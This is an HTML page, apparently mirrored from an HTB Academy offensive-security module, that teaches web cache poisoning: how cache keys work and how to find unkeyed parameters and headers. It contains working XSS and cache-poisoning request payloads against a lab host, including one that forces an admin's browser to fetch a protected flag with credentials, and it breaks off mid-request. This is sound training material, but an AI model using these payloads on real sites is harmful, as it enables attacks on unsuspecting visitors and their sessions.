@@ -1,0 +1,1179 @@
+<!doctype html>
+<html lang="id" data-theme="dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark light">
+<title>Abusing HTTP Misconfigurations · HTB Academy Library</title>
+<meta name="description" content="With billions of devices relying on it every day, HTTP is one of the most utilized protocols on the Internet. Today, web application security constitutes one of the most vital aspects of Cybersecurity, as it is…">
+<link rel="icon" href="../../assets/img/favicon.svg" type="image/svg+xml">
+<link rel="preload" href="../../assets/fonts/inter.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="../../assets/fonts/space-grotesk.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../assets/css/main.css">
+<link rel="stylesheet" href="../../assets/css/components.css">
+<link rel="stylesheet" href="../../assets/css/pages.css">
+<link rel="stylesheet" href="../../assets/css/article.css">
+<link rel="stylesheet" href="../../assets/css/responsive.css">
+<script>
+try{var t=localStorage.getItem('htb-portal-theme');if(t==='light'||t==='dark')document.documentElement.dataset.theme=t}catch(e){}
+</script>
+</head>
+<body class="page-module" data-base="../../" data-page="module">
+<a class="skip-link" href="#main">Lewati ke konten</a>
+<div class="app">
+  <aside class="sidebar" id="sidebar" aria-label="Navigasi utama">
+    <div class="sidebar-inner">
+      <a class="brand" href="../../index.html" aria-label="HTB Academy Library, dashboard">
+        <span class="brand-mark"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3 5 6v5c0 4.4 2.9 8.2 7 10 4.1-1.8 7-5.6 7-10V6z"/><path d="m9 12 2 2 4-4"/></svg><span class="brand-prompt">&gt;_</span></span>
+        <span class="brand-text"><strong>HTB Academy</strong><small>Learning Library</small></span>
+      </a>
+      <nav class="nav-main"><a href="../../index.html"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="7" height="7"/><rect x="14" y="3" width="7" height="7"/><rect x="3" y="14" width="7" height="7"/><rect x="14" y="14" width="7" height="7"/></svg><span>Dashboard</span></a><a href="../../modules/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg><span>Modul</span></a><a href="../../paths/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="6" cy="19" r="2"/><circle cx="18" cy="5" r="2"/><path d="M8 19h5a3 3 0 0 0 3-3V8"/><path d="M6 17V9a4 4 0 0 1 4-4h2"/></svg><span>Learning Path</span></a><a href="../../bookmarks/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg><span>Bookmark</span></a></nav>
+      <div class="side-section">
+        <div class="side-label">Kategori</div>
+        <div class="side-cats"><a class="side-cat" href="../../modules/?category=defensive"><span class="cat-dot cat-defensive"></span>Defensive</a><a class="side-cat" href="../../modules/?category=offensive"><span class="cat-dot cat-offensive"></span>Offensive</a><a class="side-cat" href="../../modules/?category=general"><span class="cat-dot cat-general"></span>General</a><a class="side-cat" href="../../modules/?category=purple"><span class="cat-dot cat-purple"></span>Purple</a></div>
+      </div>
+      <div class="side-section side-paths">
+        <div class="side-label">Learning path</div>
+        <a class="side-link" href="../../paths/">Lihat semua path <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></a>
+      </div>
+      <div class="sidebar-foot">
+        <div class="side-actions">
+          <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+          <span class="local-badge"><span class="dot"></span> Bookmark tersimpan lokal</span>
+        </div>
+      </div>
+    </div>
+  </aside>
+  <div class="app-main">
+    <header class="topbar">
+      <button class="icon-btn menu-btn" type="button" data-menu-toggle aria-label="Buka navigasi" aria-controls="sidebar" aria-expanded="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 7h16"/><path d="M4 12h16"/><path d="M4 17h16"/></svg></button>
+      <div class="topbar-title">Abusing HTTP Misconfigurations</div>
+      <button class="search-trigger" type="button" data-search-open aria-label="Cari modul dan materi">
+        <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><span>Cari modul atau materi…</span><kbd>Ctrl K</kbd>
+      </button>
+      <div class="topbar-right">
+        <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+      </div>
+    </header>
+    <main id="main" class="main">
+<nav class="breadcrumb"><a href="../../index.html">Dashboard</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/">Modul</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/?category=offensive">Offensive</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><span>Abusing HTTP Misconfigurations</span></nav>
+
+<header class="module-hero">
+  <div class="module-hero-main">
+    <div class="module-badges"><a class="badge cat-path" href="../../modules/?path=crest-cct-app-preparation">CREST CCT APP Preparation</a><a class="badge cat-path" href="../../modules/?path=crest-cct-inf-preparation">CREST CCT INF Preparation</a><a class="badge cat-path" href="../../modules/?path=senior-web-penetration-tester">Senior Web Penetration Tester</a></div>
+    <h1>Abusing HTTP Misconfigurations</h1>
+    <p class="module-summary">With billions of devices relying on it every day, HTTP is one of the most utilized protocols on the Internet. Today, web application security constitutes one of the most vital aspects of Cybersecurity, as it is…</p>
+    <div class="module-meta">
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m12 2 9 5-9 5-9-5z"/><path d="m3 12 9 5 9-5"/><path d="m3 17 9 5 9-5"/></svg>20 bagian</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>±69 menit</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><path d="m21 15-5-5L5 21"/></svg>50 gambar</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg>15.212 kata</span>
+    </div>
+    <div class="module-actions">
+      <button class="btn btn-primary" type="button" data-bookmark="abusing-http-misconfigurations" aria-pressed="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> <span>Bookmark</span></button>
+      <a class="btn btn-ghost" href="../../downloads/abusing-http-misconfigurations.md" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh .md</a>
+      <button class="btn btn-ghost" type="button" data-print><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 9V3h12v6"/><rect x="4" y="9" width="16" height="8" rx="2"/><path d="M6 17h12v4H6z"/></svg> Cetak</button>
+    </div>
+  </div>
+</header>
+
+<div class="reading-layout">
+  <article class="article" id="article">
+    <section class="lesson" id="section-1" data-section="1"><div class="lesson-kicker">Bagian 01</div><h1>Introduction to HTTP Misconfigurations<a class="anchor" href="#section-1" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>With billions of devices relying on it every day, HTTP is one of the most utilized protocols on the Internet. Today, web application security constitutes one of the most vital aspects of Cybersecurity, as it is essential not only to examine a web application in isolation but also to view it holistically in a real-world deployment, which includes systems such as web servers and web caches that introduce additional complexity and, therefore, an increased attack surface.</p>
+<p>In this module, we will cover three HTTP attacks that are common in modern web applications. We will discuss these attacks in detail, including how to detect, exploit, and prevent them.</p>
+<p>Web services used by many users use web caches to improve performance by reducing the load on the web server. Web caches sit between the client and the web server. They cache resources locally after retrieving them from the web server, allowing them to serve the same resource from local storage on subsequent requests. Thus, the resources do not need to be requested from the web server, reducing its load. This module will discuss vulnerabilities that can arise when web servers utilize web caches.</p>
+<p>The HTTP <code>Host</code> header has been present in HTTP requests since HTTP/1.1. It specifies the server's hostname and, optionally, the port to which the request is sent. When web servers host multiple web applications, the host header is used to determine which application the request targets, and the response is served accordingly. In this module, we will discuss vulnerabilities that can arise from improper handling of the Host header in web applications.</p>
+<p>Since HTTP is a stateless protocol, sessions are required to provide context for requests. For instance, HTTP sessions are used to perform authenticated actions without sending credentials with every request. The web application typically identifies the user by their session ID, which the user provides in a session cookie in most cases. On the server side, user information is stored in session variables associated with the corresponding session ID. The last part of this module focuses on vulnerabilities that result from improper handling of session variables.</p>
+<hr>
+<h2 id="section-1-h2-1" class="anchored">HTTP Attacks</h2>
+<h4>Web Cache Poisoning</h4>
+<p>The first HTTP attack discussed in this module is <a href="https://owasp.org/www-community/attacks/Cache_Poisoning" target="_blank" rel="noopener noreferrer">Web Cache Poisoning</a>. This attack exploits misconfigurations in web caches, combined with other vulnerabilities in the underlying web application, to target unsuspecting users. Depending on the specific vulnerability, it might be sufficient for a victim to simply access the targeted website to be exploited. Web cache poisoning can also lead to otherwise unexploitable vulnerabilities being weaponized to target a massive number of potential victims.</p>
+<h4>Host Header Attacks</h4>
+<p>The second type of attack discussed in this module is a <a href="https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/07-Input_Validation_Testing/17-Testing_for_Host_Header_Injection" target="_blank" rel="noopener noreferrer">Host Header Attack</a>. The HTTP host header contains the domain name of the requested resource and is used to tell the server which domain a user wants to access. This is required when a single server serves multiple domains or subdomains, enabling the server to identify the targeted application. Host header attacks exploit vulnerabilities in the handling of the host header. More specifically, if a web application uses the host header for authorization checks or to construct absolute links, an attacker may be able to manipulate the host header to bypass these checks or force the construction of malicious links.</p>
+<h4>Session Puzzling</h4>
+<p>The third and final attack covered in this module is <a href="https://owasp.org/www-community/vulnerabilities/Session_Variable_Overloading" target="_blank" rel="noopener noreferrer">Session Puzzling</a>. Since HTTP is a stateless protocol, session variables are necessary to keep track of a wide variety of actions commonly performed in web applications, including authentication. Session puzzling is a vulnerability that results from improper handling of session variables and can lead to authentication bypasses or account takeover. In particular, session puzzling can result from reusing the same session variable across different processes, prematurely populating session variables, or using insecure default values for session variables.</p>
+</div></section>
+<section class="lesson" id="section-2" data-section="2"><div class="lesson-kicker">Bagian 02</div><h1>Introduction to Web Cache Poisoning<a class="anchor" href="#section-2" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>Web cache poisoning is an advanced attack vector that forces a web cache to serve malicious content to unsuspecting users visiting the vulnerable site. Web caches are often used in the deployment of web applications for performance reasons, as they reduce the load on the web server. By exploiting web cache poisoning, an attacker can deliver malicious content to a large number of users. Web cache poisoning can also be used to exacerbate the severity of vulnerabilities in web applications. For instance, it can be used to deliver reflected XSS payloads to all users who visit the website, thereby eliminating the need for user interaction, which is usually required to exploit such vulnerabilities.</p>
+<p>Commonly used web caches include <a href="https://www.varnish.org/" target="_blank" rel="noopener noreferrer">Varnish</a>, <a href="https://nginx.org/" target="_blank" rel="noopener noreferrer">Nginx</a>, and <a href="http://www.squid-cache.org/" target="_blank" rel="noopener noreferrer">Squid</a>.</p>
+<hr>
+<h2 id="section-2-h2-1" class="anchored">Inner Workings of Web Caches</h2>
+<h4>Benefits of Caching</h4>
+<p>When providing a web service used by a large number of users, scalability is crucial. The more users use the service, the greater the load is on the web server. To reduce the web server load and distribute users between redundant web servers, <code>Content Delivery Networks (CDNs)</code> and reverse proxies can be used.</p>
+<p>Web caches are a part of this performance-enhancing infrastructure. They are located between the client and the server and serve content from their local storage, rather than requesting it from the web server. If a client requests a resource that is not stored in the web cache, the resource will be requested from the web server. The web cache then stores the resource locally and is thus able to respond to any future requests for that resource without needing to fetch it from the web server. Web caches typically store resources for a limited time window, allowing changes to propagate once the cache has been refreshed.</p>
+<h4>How do Web Caches work?</h4>
+<p>As discussed above, web caches store resources to reduce the load on the web server. These can be static resources, such as stylesheets or script files, but also dynamic responses generated by the web server based on user-supplied data, such as search queries. To serve cached resources, the web cache must be able to distinguish between requests to determine whether two requests can be served the same cached response or if a fresh response needs to be fetched from the web server.</p>
+<p>Just comparing requests byte-by-byte to determine whether they should be served the same response is highly inefficient, as different browsers send different headers that do not directly influence the response, for instance, the <code>User-Agent</code> header. Furthermore, web browsers commonly populate the <code>Referer</code> header to inform the web server from where a resource was requested; however, in most cases, this does not directly influence the response.</p>
+<p>To circumvent these issues, web caches use only a subset of request parameters to determine whether two requests should be served the same response. This subset is called <code>Cache Key</code>. In many default configurations, this includes the request path, the GET parameters, and the <code>Host</code> header. However, cache keys can be configured individually to include or exclude any HTTP parameters or headers, to work optimally for a specific web application.</p>
+<p>Let's have a look at an example. Assuming the web cache is configured to use the default configuration of request path, GET parameters, and host header as the cache key, the following two requests would be served the same response.</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/index.html?language=en</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>example.htb
+<span class="hljs-attribute">User-Agent</span><span class="hljs-punctuation">: </span>Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.5359.125 Safari/537.36
+<span class="hljs-attribute">Accept</span><span class="hljs-punctuation">: </span>text/html
+</code></pre></div><p>The second request has the same cache key and thus gets served the same response. The requests differ in the User-Agent header due to different operating systems and contain distinct <code>Accept</code> headers as well.</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/index.html?language=en</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>example.htb
+<span class="hljs-attribute">User-Agent</span><span class="hljs-punctuation">: </span>Mozilla/5.0 (Macintosh; Intel Mac OS X 13_1) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.1 Safari/605.1.15
+<span class="hljs-attribute">Accept</span><span class="hljs-punctuation">: </span>text/html,application/xhtml+xml,application/xml
+</code></pre></div><p>However, if a third user requests the same page in a different language via the GET parameter <code>language</code>, the cache key is different (since the GET parameters are part of the cache key), thus the web cache serves a different response. This is obviously intended behavior, as otherwise all users would be served the same cached response in the same language, rendering the <code>language</code> parameter useless:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/index.html?language=de</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>example.htb
+<span class="hljs-attribute">User-Agent</span><span class="hljs-punctuation">: </span>Mozilla/5.0 (Macintosh; Intel Mac OS X 13_1) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.1 Safari/605.1.15
+<span class="hljs-attribute">Accept</span><span class="hljs-punctuation">: </span>text/html
+</code></pre></div><p>We distinguish between <code>keyed</code> parameters and <code>unkeyed</code> parameters. All parameters that are part of the cache key are called <code>keyed</code>, while all other parameters are <code>unkeyed</code>. For instance, in the above example, the User-Agent and Accept headers are unkeyed.</p>
+<hr>
+<h2 id="section-2-h2-2" class="anchored">Web Cache Configuration</h2>
+<p>To conclude this section, let's have a look at a sample Nginx config file that configures a simple web cache:</p>
+<div class="code-block"><div class="code-head"><span>bash</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-bash">http {
+  proxy_cache_path /cache levels=1:2 keys_zone=STATIC:10m inactive=24h max_size=1g;
+
+  server {
+    listen       80;
+
+    location / {
+      proxy_pass             http://172.17.0.1:80;
+      proxy_buffering        on;
+      proxy_cache            STATIC;
+      proxy_cache_valid      2m;
+      proxy_cache_key $scheme$proxy_host$uri<span class="hljs-variable">$args</span>;
+      add_header X-Cache-Status <span class="hljs-variable">$upstream_cache_status</span>;
+    }
+  }
+}
+</code></pre></div><p>Here is a short explanation of the parameters. For a more detailed overview, have a look at the Nginx documentation <a href="https://nginx.org/en/docs/http/ngx_http_proxy_module.html" target="_blank" rel="noopener noreferrer">here</a>:</p>
+<ul>
+<li><code>proxy_cache_path</code> sets general parameters of the cache, like the storage location</li>
+<li><code>proxy_pass</code> sets the location of the web server</li>
+<li><code>proxy_buffering</code> enables buffering. This needs to be <code>on</code> for caching to work</li>
+<li><code>proxy_cache</code> sets the name of the cache (as defined in <code>proxy_cache_path</code>)</li>
+<li><code>proxy_cache_valid</code> sets the time after which the cache expires</li>
+<li><code>proxy_cache_key</code> defines the cache key</li>
+<li><code>add_header</code> adds the <code>X-Cache-Status</code> header to responses to indicate whether the response was cached</li>
+</ul>
+<p>Now, if we request the same resource twice, we can see that the first response is not cached, while the second response is served from cache, as noted by the X-Cache-Status header in the response:</p>
+<p><img class="md-image" src="../../assets/media/5c/5c5e3cd429c29e79.webp" alt="HTTP GET request to /index.php on webcache.htb. Response is 302 Found with Location: index.php?language=en and X-Cache-Status: MISS." width="1600" height="234" loading="lazy" decoding="async" data-full="../../assets/media/5c/5c5e3cd429c29e79.webp" data-caption="HTTP GET request to /index.php on webcache.htb. Response is 302 Found with Location: index.php?language=en and X-Cache-Status: MISS."></p>
+<p><img class="md-image" src="../../assets/media/4a/4aef2d259ba857d0.webp" alt="HTTP GET request to /index.php on webcache.htb. Response is 302 Found with Location: index.php?language=en and X-Cache-Status: HIT." width="1600" height="232" loading="lazy" decoding="async" data-full="../../assets/media/4a/4aef2d259ba857d0.webp" data-caption="HTTP GET request to /index.php on webcache.htb. Response is 302 Found with Location: index.php?language=en and X-Cache-Status: HIT."></p>
+<p>The cache key can be configured to only include certain GET parameters by modifying the configuration like so:</p>
+<div class="code-block"><div class="code-head"><span>bash</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-bash">&lt;SNIP&gt;
+proxy_cache_key $scheme$proxy_host$uri<span class="hljs-variable">$arg_language</span>;
+&lt;SNIP&gt;
+</code></pre></div><p>With this configuration, only the <code>language</code> parameter is keyed, while all other GET parameters are unkeyed. This results in two requests to <code>/index.html?language=de&amp;timestamp=1</code> and <code>/index.html?language=de&amp;timestamp=2</code> being served the same cached response.</p>
+</div></section>
+<section class="lesson" id="section-3" data-section="3"><div class="lesson-kicker">Bagian 03</div><h1>Identifying Unkeyed Parameters<a class="anchor" href="#section-3" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>In a web cache poisoning attack, we want to force the web cache to serve malicious content to other users. To do so, we need to identify unkeyed parameters that we can use to inject a malicious payload into the response. The parameter to deliver the payload must be unkeyed, as keyed parameters must remain the same when the victim accesses the resource. This would mean the victim has to send the malicious payload themselves, effectively resulting in a scenario similar to reflected XSS.</p>
+<p>As an example, consider a web application vulnerable to reflected XSS through the <code>ref</code> parameter. It also supports multiple languages in a <code>language</code> parameter. Let's also assume that the ref parameter is unkeyed, while the language parameter is keyed. In this case, we can deliver the payload using the URL <code>/index.php?language=en&amp;ref="&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code>. If the web cache then stores the response, we have successfully poisoned the cache, meaning all subsequent users who request the resource <code>/index.php?language=en</code> will be served our XSS payload. If the ref parameter were keyed, the victim's request would result in a different cache key, thus the web cache would not serve the poisoned response.</p>
+<p>Thus, the first step in identifying web cache poisoning vulnerabilities is identifying unkeyed parameters. Another important takeaway is that web cache poisoning facilitates the exploitation of other vulnerabilities already present in the underlying web application, such as reflected XSS or host header vulnerabilities. In some cases, however, web cache poisoning can turn un-exploitable issues in a default/plain web server setting into exploitable vulnerabilities. It can also lead to vulnerabilities on its own, such as <code>Denial-of-Service</code>.</p>
+<hr>
+<p>Unkeyed request parameters can be identified by observing whether a cached or fresh response was served. As discussed previously, request parameters include the path, GET parameters, and HTTP headers. Determining whether a response was cached can be hard. In our lab, the server informs us via the <code>X-Cache-Status</code> header; however, in a real-world setting, this may not be the case. Instead, we can achieve this manually by changing parameters and carefully observing the response. For instance, if we change a parameter value and the response remains the same, it indicates that the parameter is unkeyed and that we were served the same cached response twice. Let's start with a simple example to illustrate a cache poisoning scenario.</p>
+<h2 id="section-3-h2-1" class="anchored">Unkeyed GET Parameters</h2>
+<p>Our web application is a simple site displaying some text and allowing us to embed our own text:</p>
+<p><img class="md-image" src="../../assets/media/8a/8af5213028066136.webp" alt="Simple Website page with navigation tabs for Home, Admin Area, and Flag. Contains a Lorem Ipsum text section, content input field, and news updates about performance improvements and multi-language support." width="1134" height="378" loading="lazy" decoding="async" data-full="../../assets/media/8a/8af5213028066136.webp" data-caption="Simple Website page with navigation tabs for Home, Admin Area, and Flag. Contains a Lorem Ipsum text section, content input field, and news updates about performance improvements and multi-language support."></p>
+<p>The web application sets the GET parameter <code>language</code>, and our content is embedded via the <code>content</code> parameter. Let's investigate if either of those parameters is unkeyed. To do so, we first send an initial request with only the <code>language</code> parameter. The first request results in a cache miss, while the second response was cached (as indicated by the <code>X-Cache-Status</code> header in the response):</p>
+<p><img class="md-image" src="../../assets/media/b1/b1ee0e0d13ff563c.webp" alt="HTTP GET request to /index.php?language=en on webcache.htb. Response is 200 OK with X-Cache-Status: HIT." width="1600" height="235" loading="lazy" decoding="async" data-full="../../assets/media/b1/b1ee0e0d13ff563c.webp" data-caption="HTTP GET request to /index.php?language=en on webcache.htb. Response is 200 OK with X-Cache-Status: HIT."></p>
+<p>When we now send a different value for the language parameter, we see that the response differs, and we get a cache miss. Therefore, the language parameter has to be keyed:</p>
+<p><img class="md-image" src="../../assets/media/9a/9ab49c4dea3dde26.webp" alt="HTTP GET request to /index.php?language=de on webcache.htb. Response is 200 OK with X-Cache-Status: MISS." width="1600" height="237" loading="lazy" decoding="async" data-full="../../assets/media/9a/9ab49c4dea3dde26.webp" data-caption="HTTP GET request to /index.php?language=de on webcache.htb. Response is 200 OK with X-Cache-Status: MISS."></p>
+<p>We can apply the same logic to the <code>content</code> parameter. When we send the following series of requests, we can observe the following behavior:</p>
+<ul>
+<li>Request to <code>/index.php?language=test&amp;content=HelloWorld</code> results in a cache miss</li>
+<li>The same request to <code>/index.php?language=test&amp;content=HelloWorld</code> results in a cache hit</li>
+<li>Request to <code>/index.php?language=test&amp;content=SomethingDifferent</code> results in a cache miss again</li>
+</ul>
+<p>Since the third request triggers a cache miss, we can infer that the cache key was different from those of the first two requests. However, since only the <code>content</code> parameter differs, it must be keyed. Therefore, both the language and content parameters are keyed, so no luck here.</p>
+<p>Further investigation of the web application reveals that attempting to access the admin panel and using the link to go back sets a third parameter called <code>ref</code>. Let's reapply our testing to determine if this parameter is keyed or unkeyed. We can observe the following behavior:</p>
+<ul>
+<li>Request to <code>/index.php?language=valuewedidnotusebefore&amp;ref=test123</code> results in a cache miss</li>
+<li>The same request to <code>/index.php?language=valuewedidnotusebefore&amp;ref=test123</code> results in a cache hit</li>
+<li>Request to <code>/index.php?language=valuewedidnotusebefore&amp;ref=Hello</code> also results in a cache hit</li>
+</ul>
+<p>This time, the third request also triggers a cache hit. Since the <code>ref</code> parameter is different, however, we know it must be unkeyed. Now we need to find out whether we can inject a malicious payload via the ref parameter.</p>
+<p>Before we proceed, here are a few remarks on this technique for determining keyed and unkeyed parameters. It works well in our test environment; however, in a real engagement where the target site is potentially accessed by a large number of users during our testing, it is close to impossible to determine whether we received a cached response due to an unkeyed parameter or because another user's request resulted in the response being cached. We should therefore always use <code>Cache Busters</code> in a real-world engagement, which we will discuss in a later section.</p>
+<p>Now, to determine whether the <code>ref</code> parameter is exploitable, we need to examine its impact on the response content. We can see that its value is reflected in the submission form:</p>
+<p><img class="md-image" src="../../assets/media/0f/0fe3591626fa33a9.webp" alt="HTTP GET request to /index.php?language=test&amp;ref=HelloWorld on webcache.htb. Response includes HTML with hidden input fields for language and ref, values set to &quot;test&quot; and &quot;HelloWorld&quot;." width="1600" height="196" loading="lazy" decoding="async" data-full="../../assets/media/0f/0fe3591626fa33a9.webp" data-caption="HTTP GET request to /index.php?language=test&amp;ref=HelloWorld on webcache.htb. Response includes HTML with hidden input fields for language and ref, values set to &quot;test&quot; and &quot;HelloWorld&quot;."></p>
+<p>Since no sanitization is applied, we can easily break out of the HTML element and trigger a reflected XSS like so:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/index.php?language=unusedvalue&amp;ref="&gt;&lt;script&gt;alert(1)&lt;/script&gt;</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>webcache.htb
+
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> Remember to use a value for the language parameter that was never used before to avoid receiving a cached response.</p>
+    </div>
+</div>
+<p>This allows us to poison the cache for any user who browses the page in our targeted language. Our goal is to force an admin user to reveal the flag by requesting <code>/admin.php?reveal_flag=1</code>, which we are unauthorized to do. We are not going into detail about the XSS payload here, but we can achieve this with a payload similar to the following. For more details, check out the <code>Cross-Site Scripting (XSS)</code> module <a href="https://academy.hackthebox.com/module/details/103" target="_blank" rel="noopener noreferrer">here</a>.</p>
+<div class="code-block"><div class="code-head"><span>js</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-js">&lt;script&gt;<span class="hljs-keyword">var</span> xhr=<span class="hljs-keyword">new</span> <span class="hljs-title class_">XMLHttpRequest</span>();xhr.<span class="hljs-title function_">open</span>(<span class="hljs-string">'GET'</span>,<span class="hljs-string">'/admin.php?reveal_flag=1'</span>,<span class="hljs-literal">true</span>);xhr.<span class="hljs-property">withCredentials</span>=<span class="hljs-literal">true</span>;xhr.<span class="hljs-title function_">send</span>();&lt;/script&gt;
+</code></pre></div><p>This results in the following cache poisoning request, assuming our victim visits the site with the <code>language=de</code> parameter (after adding <code>"&gt;</code> for XSS injection):</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/index.php?language=de&amp;ref=%22%3E%3Cscript%3Evar%20xhr%20=%20new%20XMLHttpRequest();xhr.open(%27GET%27,%20%27/admin.php?reveal_flag=1%27,%20true);xhr.withCredentials%20=%20true;xhr.send();%3C/script%3E</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>webcache.htb
+
+</code></pre></div><p>After poisoning the cache and waiting for a while, the admin should visit the site, trigger our XSS payload, and reveal the flag for us.</p>
+<h2 id="section-3-h2-2" class="anchored">Unkeyed Headers</h2>
+<p>As with unkeyed GET parameters, it can be common to find unkeyed HTTP headers that influence the web server's response. In the current web application, assume we found the custom HTTP header  <code>X-Backend-Server</code>, which seems to be a leftover debug header that influences the location from which a debug script is loaded:</p>
+<p><img class="md-image" src="../../assets/media/e4/e44a59b30b6c6526.webp" alt="HTTP GET request to /index.php?language=en on webcache.htb with X-Backend-Server: testserver.htb. Response includes HTML with a script tag sourcing testserver.htb/debug/js/debug.js." width="1600" height="197" loading="lazy" decoding="async" data-full="../../assets/media/e4/e44a59b30b6c6526.webp" data-caption="HTTP GET request to /index.php?language=en on webcache.htb with X-Backend-Server: testserver.htb. Response includes HTML with a script tag sourcing testserver.htb/debug/js/debug.js."></p>
+<p>We can apply the same methodology from before to determine that this header is unkeyed. Since this header is reflected without sanitization, we can also use it to exploit an XSS vulnerability. We can thus use the header to deliver the same payload as before with the following request:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/index.php?language=de</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>webcache.htb
